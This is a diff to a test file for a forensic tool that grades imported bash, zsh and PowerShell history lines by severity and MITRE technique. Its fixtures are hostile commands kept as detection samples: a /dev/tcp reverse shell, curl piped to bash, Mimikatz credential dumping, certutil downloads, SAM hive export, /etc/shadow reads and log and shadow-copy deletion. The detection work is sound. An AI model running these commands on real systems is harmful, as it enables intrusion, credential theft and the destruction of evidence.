@@ -1,10 +1,15 @@
 import { describe, it, expect } from "vitest";
 import {
+  isShellHistoryFile,
   looksLikeBashHistory,
   parseShellHistory,
   parseShellHistoryFile,
+  shellHistoryGrade,
   userFromHistoryFilename,
 } from "../../src/analysis/bashHistoryImport.js";
+import { correlateEvents } from "../../src/analysis/correlate.js";
+import type { SiemEvent } from "../../src/analysis/siemImport.js";
+import type { ForensicEvent } from "../../src/analysis/stateTypes.js";
 
 // bash with HISTTIMEFORMAT (a `#<epoch>` line before each command).
 const BASH_TS = `#1715688062
@@ -58,6 +63,9 @@ describe("parseShellHistoryFile — classification + IOCs", () => {
     const ssh = r.events.find((e) => /ssh /.test(e.description));
     expect(ssh?.severity).toBe("Low");
     expect(ssh?.mitreTechniques).toContain("T1021.004");
+    const [exe] = parseShellHistoryFile("ssh.exe nina.kapoor@192.0.2.10").events;
+    expect(exe.severity).toBe("Low"); // the same command typed with .exe (#4226)
+    expect(exe.mitreTechniques).toContain("T1021.004");
     const cat = r.events.find((e) => /cat \/etc\/fstab/.test(e.description));
     expect(cat?.severity).toBe("Info");
     expect(cat?.description).toContain("[nina.kapoor]");
@@ -183,10 +191,158 @@ describe("parseShellHistoryFile — classification + IOCs", () => {
   });
 });
 
+// #4220: in a PowerShell console history a command gets the grade it gets in a transcript.
+describe("parseShellHistoryFile — PowerShell console history", () => {
+  const grade = (line: string, powershell?: boolean) => {
+    const e = parseShellHistoryFile(line, { powershell }).events[0];
+    return { severity: e.severity, mitre: e.mitreTechniques ?? [] };
+  };
+
+  it.each([
+    ["Invoke-Mimikatz -DumpCreds", "High"],
+    ["(New-Object Net.WebClient).DownloadFile('http://203.0.113.5/a.bin','C:\\Temp\\a.bin')", "Medium"],
+    ["certutil -urlcache -split -f http://203.0.113.5/a.bin a.bin", "Medium"],
+    ["net user helper1 Example-Word-1 /add", "Medium"],
+  ])("grades %s %s", (line, severity) => {
+    expect(grade(line, true).severity).toBe(severity);
+    expect(grade(line, true).mitre).toContain("T1059.001");
+  });
+
+  it("keeps the text of the row", () => {
+    const [e] = parseShellHistoryFile("Invoke-Mimikatz", { powershell: true, user: "jdoe" }).events;
+    expect(e.description).toBe("Shell command [jdoe]: Invoke-Mimikatz");
+  });
+
+  it("never lowers a grade or drops a label the shell rules gave", () => {
+    for (const line of [
+      "wevtutil cl Security",
+      "vssadmin delete shadows /all",
+      "reg save HKLM\\SAM C:\\Temp\\s.hiv",
+      "scp C:\\Temp\\a.zip helper1@192.0.2.10:/srv/in",
+      "curl http://203.0.113.5/a.bin -o a.bin",
+    ]) {
+      const before = grade(line);
+      const after = grade(line, true);
+      expect(after.severity, line).toBe(before.severity);
+      expect(after.mitre, line).toEqual(expect.arrayContaining(before.mitre));
+      if (!line.startsWith("reg")) expect(after.mitre, line).not.toContain("T1003");
+    }
+  });
+
+  it("leaves ordinary Linux lines at Info in any other shell history", () => {
+    for (const line of [
+      "iex -S mix",
+      "docker run -e /usr/local/share/app/config/settings img",
+      "cd /srv/app/add",
+    ])
+      expect(grade(line).severity, line).toBe("Info");
+  });
+});
+
+// #4221: the import compared the first 400 characters and showed the first 600.
+describe("parseShellHistoryFile — long commands that differ only near the end (#4221)", () => {
+  const rows = (...commands: string[]) =>
+    parseShellHistoryFile(commands.map((c) => `#1715688062\n${c}`).join("\n"), { user: "user1" }).events;
+  const stored = (events: SiemEvent[], prefix: string): ForensicEvent[] =>
+    events.map((e, i) => ({
+      ...e,
+      id: `${prefix}e${i + 1}`,
+      mitreTechniques: e.mitreTechniques ?? [],
+      relatedFindingIds: [],
+      sourceScreenshots: [],
+    }));
+  const fetch = (header: number, end: string) =>
+    `curl -H 'X-Example: ${"part ".repeat(header / 5)}' http://192.0.2.10/${end}`;
+
+  it.each([450, 800])("gives two pages behind a header of %i characters two rows", (header) => {
+    const commands = [fetch(header, "one.html"), fetch(header, "two.html")];
+    const events = rows(...commands);
+    expect(events).toHaveLength(2);
+    for (const c of commands)
+      expect(events.filter((e) => `${e.description}\n${e.commandLine ?? ""}`.includes(c))).toHaveLength(1);
+    const once = correlateEvents(stored(events, "a"));
+    expect(once).toHaveLength(2);
+    expect(correlateEvents([...once, ...stored(rows(...commands), "b")])).toHaveLength(2);
+  });
+
+  it("keeps the grade of each command: a plain fetch is not High because another is piped to a shell", () => {
+    const commands = [fetch(800, "x.sh"), `${fetch(800, "x.sh")} | bash`];
+    const alone = commands.map((c) => rows(c)[0].severity);
+    expect(alone[1]).toBe("High");
+    expect(alone[0]).not.toBe("High");
+    expect(
+      rows(...commands)
+        .map((e) => e.severity)
+        .sort(),
+    ).toEqual([...alone].sort());
+  });
+
+  it("counts the same long command on one row", () => {
+    expect(rows(fetch(800, "one.html"), fetch(800, "one.html"))).toMatchObject([{ count: 2 }]);
+  });
+
+  it("shows a row of 600 characters whole, and a mark at the end of a longer one", () => {
+    const start = "Shell command [user1]: ";
+    const command = (length: number) => "ls /srv/".padEnd(length - start.length, "x");
+    const [fits] = rows(command(600));
+    expect(fits.description).toBe(start + command(600));
+    expect(fits).not.toHaveProperty("commandLine");
+    const [long] = rows(command(601));
+    expect(long.description).toMatch(/x#[0-9a-f]{16}$/);
+    expect(long.description).toHaveLength(600);
+    expect(long.commandLine).toBe(command(601));
+  });
+});
+
 describe("userFromHistoryFilename", () => {
   it("strips the import sequence prefix and history suffix", () => {
     expect(userFromHistoryFilename("0001_nina.kapoor.bash_history")).toBe("nina.kapoor");
     expect(userFromHistoryFilename("root.zsh_history")).toBe("root");
     expect(userFromHistoryFilename("0007_svc-backup.bash_history")).toBe("svc-backup");
+  });
+});
+
+// #4229: Velociraptor reads the same files line by line, and its rows name the file by its path.
+describe("isShellHistoryFile", () => {
+  it.each([
+    "/root/.bash_history",
+    "/home/user1.example/.zsh_history",
+    "/home/user1.example/.ash_history",
+    "/Users/user1/.zsh_sessions/0A1B2C3D.history",
+    "C:\\Users\\jdoe23456789\\.bash_history",
+    ".bash_history",
+  ])("is true for %s", (path) => {
+    expect(isShellHistoryFile(path)).toBe(true);
+  });
+
+  it.each([
+    "/home/user1.example/.python_history",
+    "/home/user1.example/.mysql_history",
+    "/home/user1.example/.bashrc",
+    "/home/user1.example/.bash_history/notes.txt",
+    "C:\\Users\\jdoe23456789\\ConsoleHost_history.txt",
+    "",
+  ])("is false for %s", (path) => {
+    expect(isShellHistoryFile(path)).toBe(false);
+  });
+});
+
+describe("shellHistoryGrade", () => {
+  it.each([
+    "bash -i >& /dev/tcp/203.0.113.5/4444 0>&1",
+    "curl http://203.0.113.5/a.sh | bash",
+    "cat /etc/shadow",
+    "history -c",
+    "rm -rf /var/log/auth.log",
+    "crontab -e",
+    "sudo -l",
+    "wget http://203.0.113.5/a.bin",
+    "whoami",
+    "ls -la",
+  ])("gives %s the grade of the imported file, with and without a zsh time", (line) => {
+    const [row] = parseShellHistoryFile(line).events;
+    const wanted = { severity: row.severity, mitre: row.mitreTechniques ?? [] };
+    expect(shellHistoryGrade(line)).toEqual(wanted);
+    expect(shellHistoryGrade(`: 1715688062:0;${line}`)).toEqual(wanted);
   });
 });
